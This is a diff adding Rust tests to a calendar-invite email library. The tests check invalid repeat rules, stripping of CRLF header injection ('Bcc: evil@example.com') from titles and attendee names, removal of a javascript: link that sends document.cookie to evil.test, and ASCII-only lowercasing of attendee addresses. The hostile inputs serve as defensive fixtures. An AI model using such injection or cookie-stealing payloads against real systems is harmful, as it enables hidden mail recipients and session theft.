@@ -236,6 +236,13 @@ async fn an_invite_needs_a_uid_and_someone_to_go_to() {
             );
             assert!(error.to_string().contains(".uid("), "{error}");
 
+            let unreadable = launch().repeat(laravel_calendar::Repeat::monthly().on_day(40));
+            let error = Invite::request(&unreadable).await.unwrap_err();
+            assert!(
+                matches!(error.downcast_ref::<Error>(), Some(Error::BadRepeat { .. })),
+                "{error}"
+            );
+
             let nobody = Event::create("Launch")
                 .uid("launch@acme.test")
                 .starts_at(starts);
@@ -338,4 +345,61 @@ fn replies_from_gmail_and_outlook_read_as_an_answer() {
         let error = Reply::parse(text).unwrap_err().to_string();
         assert!(error.contains(says), "{text:?}: {error}");
     }
+}
+
+#[laravel::test]
+async fn a_line_break_in_a_title_or_a_name_doesnt_stop_the_invite() {
+    let cluster = cluster(1).await;
+    cluster
+        .on(0, async || {
+            let starts: Timestamp = "2026-12-11T15:00:00Z".parse().unwrap();
+            let event = Event::create("Launch\r\nBcc: evil@example.com")
+                .uid("launch-2026@acme.test")
+                .starts_at(starts)
+                .attendee(("ann@example.com", "Ann\r\nBcc: evil@example.com"))
+                .attendee("bo@example.com");
+            let email = mail::render(Invite::request(&event).await.unwrap()).unwrap();
+            assert_eq!(
+                email.subject(),
+                "Invitation: Launch Bcc: evil@example.com @ Fri Dec 11, 2026 15:00 (UTC)"
+            );
+            assert!(email.has_to("ann@example.com") && email.has_to("bo@example.com"));
+            let mime = String::from_utf8(email.to_mime().await.unwrap()).unwrap();
+            let (headers, _) = mime.split_once("\r\n\r\n").unwrap();
+            assert!(
+                !headers.to_ascii_lowercase().contains("\nbcc:"),
+                "{headers}"
+            );
+
+            let custom = Invite::request(&event)
+                .await
+                .unwrap()
+                .subject("You're in\nBcc: x");
+            assert_eq!(mail::render(custom).unwrap().subject(), "You're in Bcc: x");
+        })
+        .await;
+}
+
+#[laravel::test]
+async fn the_invite_links_only_to_a_web_page() {
+    let cluster = cluster(1).await;
+    cluster
+        .on(0, async || {
+            let event = launch().url("javascript:fetch('https://evil.test/'+document.cookie)");
+            let email = mail::render(Invite::request(&event).await.unwrap()).unwrap();
+            let html = email.html().unwrap();
+            assert!(!html.contains("javascript:"), "{html}");
+            assert!(!email.text().unwrap().contains("javascript:"));
+        })
+        .await;
+}
+
+#[test]
+fn a_replys_attendee_is_lowercased_in_ascii_only() {
+    // U+212A KELVIN SIGN lowercases to a plain `k` in Unicode.
+    let reply = Reply::parse(
+        "BEGIN:VCALENDAR\r\nMETHOD:REPLY\r\nBEGIN:VEVENT\r\nUID:x\r\nATTENDEE;PARTSTAT=ACCEPTED:mailto:\u{212A}ate@Example.com\r\nEND:VEVENT\r\nEND:VCALENDAR\r\n",
+    )
+    .unwrap();
+    assert_eq!(reply.attendee, "\u{212A}ate@example.com");
 }
